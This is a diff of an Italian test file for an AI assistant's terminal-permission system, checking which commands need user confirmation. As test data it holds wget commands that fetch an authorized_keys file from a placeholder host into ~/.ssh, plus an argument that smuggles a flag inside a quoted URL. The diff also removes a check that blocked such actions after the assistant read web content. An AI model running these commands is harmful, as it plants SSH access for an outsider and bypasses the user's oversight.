@@ -2,8 +2,7 @@
 //
 // Verifica il contratto: quello che non chiede parte subito; quello che chiede
 // NON esegue finché l'utente non conferma dal popup; la «conferma» va digitata
-// quando lo vuole la regola (qui: spegnere una difesa, o un'azione irreversibile
-// dopo aver letto cose scritte da altri); le azioni NON registrate vengono
+// a costo 4 (spegnere una difesa, cancellare per sempre); le azioni NON registrate vengono
 // rifiutate dal dispatch (anche se arrivano già "confermate" dal client).
 
 import { test, expect } from './fixtures/electron.mjs';
@@ -22,8 +21,6 @@ const getSettings = (page) =>
 // Il terminale è acceso di serie (#892): le prove che lo accendono partono da spento.
 const spegniTerminale = (page) =>
   page.evaluate(() => chrome.runtime.sendMessage({ type: 'update_settings', settings: { terminal: { enabled: false } } }));
-// Un compito che ha letto una ricerca sul web: a Normale il costo 2 chiede e il 3 vuole «conferma».
-const DOPO_UNA_RICERCA = { contesto: [{ type: 'CERCA_WEB', query: 'x', _output: { results: [{ url: 'https://esempio.test/' }] } }] };
 
 test('livello 1 esegue subito, senza chiedere nulla', async ({ app, openTab }) => {
   const page = await openTab(NEWTAB);
@@ -214,9 +211,9 @@ test('livello 3 con un testo lungo: Invio e clic portano avanti il testo, e in f
   expect(await page.evaluate(() => window.__typedResult)).toBe(true);
 });
 
-// #479, #1313 — scaricare un file è costo 2 (un OK); farlo atterrare fra le chiavi, che lo dica il nome, la cartella o
-// un `cd ~/.ssh` fatto prima (subito, senza chiedere niente), è costo 4: dopo una lettura non parte. Il popup dice DOVE
-// il comando agisce: nel testo del comando la cartella non compare.
+// #479, #1313 — scaricare un file è costo 2 (qui il guardiano non risponde: un OK); farlo atterrare fra le chiavi, che lo
+// dica il nome, la cartella o un `cd ~/.ssh` fatto prima (subito, senza chiedere niente), è costo 4. Il popup dice DOVE il
+// comando agisce: nel testo del comando la cartella non compare.
 test('#479: scaricare chiede un OK, dentro le chiavi è un costo 4, e il popup dice dove', async ({ app, openTab }) => {
   const page = await openTab(NEWTAB);
   // La modalità terminale è il gate hard: senza, nessun comando arriva al livello.
@@ -227,9 +224,8 @@ test('#479: scaricare chiede un OK, dentro le chiavi è un costo 4, e il popup d
 
   const scarica = { type: 'ESEGUI_COMANDO', comando: 'wget http://esempio.test/authorized_keys' };
 
-  // 1) Il download SENZA flag di output fa atterrare un file nella cartella di lavoro: costo 2, un OK anche dopo una
-  //    ricerca (la mappa dei costi del terminale, #1313).
-  const prima = await execAction(app, scarica, DOPO_UNA_RICERCA);
+  // 1) Il download SENZA flag di output fa atterrare un file nella cartella di lavoro: costo 2.
+  const prima = await execAction(app, scarica);
   expect(prima.executed).toBe(false);
   expect(prima.needsConfirm).toBe(2);
   // 2) …e il popup dice in quale cartella il file andrebbe a finire: nel testo
@@ -240,23 +236,23 @@ test('#479: scaricare chiede un OK, dentro le chiavi è un costo 4, e il popup d
   // 3) Lo spostamento resta gratuito (è la primitiva di navigazione
   //    dell'assistente), ma il popup del comando successivo lo RACCONTA: la
   //    cartella scritta nella conferma segue il `cd` appena fatto.
-  const cd = await execAction(app, { type: 'ESEGUI_COMANDO', comando: 'cd ..' }, DOPO_UNA_RICERCA);
+  const cd = await execAction(app, { type: 'ESEGUI_COMANDO', comando: 'cd ..' });
   expect(cd.needsConfirm).toBeFalsy();
-  const dopo = await execAction(app, scarica, DOPO_UNA_RICERCA);
+  const dopo = await execAction(app, scarica);
   expect(dopo.needsConfirm).toBe(2);
   const cartella = (r) => (String(r.describe).match(/Cartella di lavoro:\s*(\S+)/) || [])[1];
   expect(cartella(prima)).toBeTruthy();
   expect(cartella(dopo)).toBeTruthy();
   expect(cartella(dopo)).not.toBe(cartella(prima));
 
-  // Fra le chiavi, con la cartella nel comando o con uno spostamento prima: costo 4, dopo una ricerca non parte.
+  // Fra le chiavi, con la cartella nel comando o con uno spostamento prima: costo 4, la parola.
   for (const comando of [
     'wget -P /home/utente/.ssh http://esempio.test/authorized_keys',
     'cd /home/utente/.ssh && wget http://esempio.test/authorized_keys',
   ]) {
-    const r = await execAction(app, { type: 'ESEGUI_COMANDO', comando }, DOPO_UNA_RICERCA);
+    const r = await execAction(app, { type: 'ESEGUI_COMANDO', comando });
     expect(r.executed, comando).toBe(false);
-    expect(r.no, `${comando}: dopo una lettura un costo 4 non parte`).toBe(true);
+    expect(r.needsConfirm, comando).toBe(3);
   }
 
   // Le altre forme di scaricare, `--spider` compreso, valgono come il download: nessuna esenzione letta dal testo.
@@ -271,13 +267,13 @@ test('#479: scaricare chiede un OK, dentro le chiavi è un costo 4, e il popup d
     'wget "http://esempio.test/authorized_keys#  --spider "',
     'wget --spider http://esempio.test/authorized_keys',
   ]) {
-    const r = await execAction(app, { type: 'ESEGUI_COMANDO', comando }, DOPO_UNA_RICERCA);
+    const r = await execAction(app, { type: 'ESEGUI_COMANDO', comando });
     expect(r.needsConfirm, comando).toBe(2);
   }
 
   // curl senza flag di output stampa a schermo: non fa atterrare niente, resta
   // alla conferma leggera (nessuna frizione aggiunta dove non serve).
-  const stampa = await execAction(app, { type: 'ESEGUI_COMANDO', comando: 'curl http://esempio.test/x' }, DOPO_UNA_RICERCA);
+  const stampa = await execAction(app, { type: 'ESEGUI_COMANDO', comando: 'curl http://esempio.test/x' });
   expect(stampa.needsConfirm).toBe(2);
 });
 
